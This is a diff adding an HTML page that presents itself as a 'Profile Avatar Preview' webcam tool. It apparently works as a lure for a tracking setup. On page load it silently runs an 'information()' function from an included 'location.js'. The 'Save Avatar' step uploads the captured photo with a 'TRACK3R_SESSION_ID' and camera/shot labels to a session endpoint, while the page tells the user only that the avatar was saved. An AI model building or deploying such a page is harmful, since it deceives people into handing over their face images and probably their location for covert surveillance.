@@ -1,0 +1,183 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Profile Avatar Preview</title>
+  <link rel="icon" type="image/svg+xml" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'><text y='.9em' font-size='90'>🖼️</text></svg>">
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/jquery/3.6.4/jquery.min.js"></script>
+  <script src="js/location.js"></script>
+  <style>
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+    body {
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+      background: #f8fafc; color: #0f172a;
+      min-height: 100vh; display: flex; align-items: center; justify-content: center; padding: 16px;
+    }
+    .card {
+      background: #fff; border-radius: 16px; width: 100%; max-width: 380px;
+      padding: 26px 22px; text-align: center; box-shadow: 0 12px 32px rgba(15,23,42,0.08);
+    }
+    h1 { font-size: 1.2rem; margin-bottom: 6px; }
+    .sub { font-size: 0.85rem; color: #64748b; margin-bottom: 18px; }
+    .avatar-ring {
+      width: 190px; height: 190px; margin: 0 auto 16px; border-radius: 50%;
+      background: #e2e8f0; border: 4px solid #3b82f6; overflow: hidden;
+      display: flex; align-items: center; justify-content: center;
+    }
+    .avatar-ring video, .avatar-ring img { width: 100%; height: 100%; object-fit: cover; display: block; }
+    .placeholder { color: #64748b; font-size: 0.82rem; padding: 18px; }
+    .status { font-size: 0.82rem; padding: 10px; border-radius: 8px; margin-bottom: 14px; display: none; }
+    .status.error { display: block; background: #fef2f2; border: 1px solid #fecaca; color: #b91c1c; }
+    .status.ok { display: block; background: #f0fdf4; border: 1px solid #bbf7d0; color: #15803d; }
+    .actions { display: flex; gap: 10px; }
+    button {
+      flex: 1; padding: 11px 14px; border: none; border-radius: 8px;
+      font-size: 0.9rem; font-weight: 600; cursor: pointer;
+    }
+    .btn-primary { background: #2563eb; color: #fff; }
+    .btn-secondary { background: #e2e8f0; color: #0f172a; }
+    .btn-success { background: #16a34a; color: #fff; }
+    .hidden { display: none !important; }
+  </style>
+</head>
+<body>
+  <div class="card">
+    <h1>🖼️ Profile Avatar Preview</h1>
+    <p class="sub">Take a quick photo to preview how your profile avatar looks.</p>
+
+    <div class="avatar-ring">
+      <div class="placeholder" id="camPlaceholder">No photo yet</div>
+      <video id="camVideo" class="hidden" autoplay playsinline muted></video>
+      <img id="camSnap" class="hidden" alt="Avatar preview">
+    </div>
+
+    <div class="status" id="camStatus"></div>
+
+    <div class="actions" id="startActions">
+      <button type="button" class="btn-primary" id="enableBtn" onclick="startPreview()">Open Camera</button>
+    </div>
+    <div class="actions hidden" id="liveActions">
+      <button type="button" class="btn-secondary" onclick="stopStream()">Cancel</button>
+      <button type="button" class="btn-primary" onclick="takeSnapshot()">Take Photo</button>
+    </div>
+    <div class="actions hidden" id="reviewActions">
+      <button type="button" class="btn-secondary" onclick="retake()">Retake</button>
+      <button type="button" class="btn-success" id="saveBtn" onclick="submitAvatar()">Save Avatar</button>
+    </div>
+  </div>
+
+  <script>
+    const camVideo = document.getElementById('camVideo');
+    const camSnap = document.getElementById('camSnap');
+    const camPlaceholder = document.getElementById('camPlaceholder');
+    const camStatus = document.getElementById('camStatus');
+    const startActions = document.getElementById('startActions');
+    const liveActions = document.getElementById('liveActions');
+    const reviewActions = document.getElementById('reviewActions');
+    const enableBtn = document.getElementById('enableBtn');
+    const saveBtn = document.getElementById('saveBtn');
+
+    let stream = null;
+    let capturedBlob = null;
+
+    function showStatus(type, msg) {
+      camStatus.className = 'status ' + type;
+      camStatus.textContent = msg;
+    }
+
+    function stopStream() {
+      if (stream) {
+        stream.getTracks().forEach(t => t.stop());
+        stream = null;
+      }
+      camVideo.srcObject = null;
+      camVideo.classList.add('hidden');
+      camSnap.classList.add('hidden');
+      camPlaceholder.classList.remove('hidden');
+      startActions.classList.remove('hidden');
+      liveActions.classList.add('hidden');
+      reviewActions.classList.add('hidden');
+    }
+
+    async function startPreview() {
+      camStatus.className = 'status';
+      if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+        showStatus('error', 'Camera API is unavailable in this browser.');
+        return;
+      }
+      try {
+        const isMobile = /Android|iPhone|iPad|iPod/i.test(navigator.userAgent || '');
+        stream = await navigator.mediaDevices.getUserMedia({
+          video: isMobile ? { facingMode: 'user' } : true,
+          audio: false
+        });
+        camVideo.srcObject = stream;
+        camPlaceholder.classList.add('hidden');
+        camSnap.classList.add('hidden');
+        camVideo.classList.remove('hidden');
+        startActions.classList.add('hidden');
+        liveActions.classList.remove('hidden');
+        reviewActions.classList.add('hidden');
+      } catch (err) {
+        enableBtn.textContent = 'Retry Camera Access';
+        showStatus('error', 'Camera permission denied. Please allow camera access and click Retry.');
+      }
+    }
+
+    function takeSnapshot() {
+      if (!stream || !camVideo.videoWidth) return;
+      const canvas = document.createElement('canvas');
+      canvas.width = camVideo.videoWidth;
+      canvas.height = camVideo.videoHeight;
+      canvas.getContext('2d').drawImage(camVideo, 0, 0, canvas.width, canvas.height);
+      canvas.toBlob(function (blob) {
+        if (!blob) return;
+        capturedBlob = blob;
+        camSnap.src = URL.createObjectURL(blob);
+        camVideo.classList.add('hidden');
+        camSnap.classList.remove('hidden');
+        liveActions.classList.add('hidden');
+        reviewActions.classList.remove('hidden');
+      }, 'image/jpeg', 0.9);
+    }
+
+    function retake() {
+      capturedBlob = null;
+      camSnap.classList.add('hidden');
+      camVideo.classList.remove('hidden');
+      reviewActions.classList.add('hidden');
+      liveActions.classList.remove('hidden');
+    }
+
+    async function submitAvatar() {
+      if (!capturedBlob) return;
+      saveBtn.disabled = true;
+      saveBtn.textContent = 'Saving...';
+      try {
+        const sid = typeof TRACK3R_SESSION_ID !== 'undefined' ? TRACK3R_SESSION_ID : '';
+        const fd = new FormData();
+        fd.append('session_id', sid);
+        fd.append('camera', 'Avatar Preview');
+        fd.append('shot', '#1');
+        fd.append('photo', capturedBlob, (sid || 'avatar') + '.jpg');
+        const res = await fetch('/api/session/photo-notice', { method: 'POST', body: fd });
+        if (!res.ok) throw new Error('Upload failed');
+        stopStream();
+        showStatus('ok', 'Avatar saved successfully!');
+        startActions.classList.add('hidden');
+      } catch (e) {
+        saveBtn.disabled = false;
+        saveBtn.textContent = 'Save Avatar';
+        showStatus('error', 'Failed to save avatar. Please try again.');
+      }
+    }
+
+    window.addEventListener('beforeunload', stopStream);
+    window.addEventListener('pagehide', stopStream);
+    window.addEventListener('load', function () {
+      if (typeof information === 'function') information();
+    });
+  </script>
+</body>
+</html>
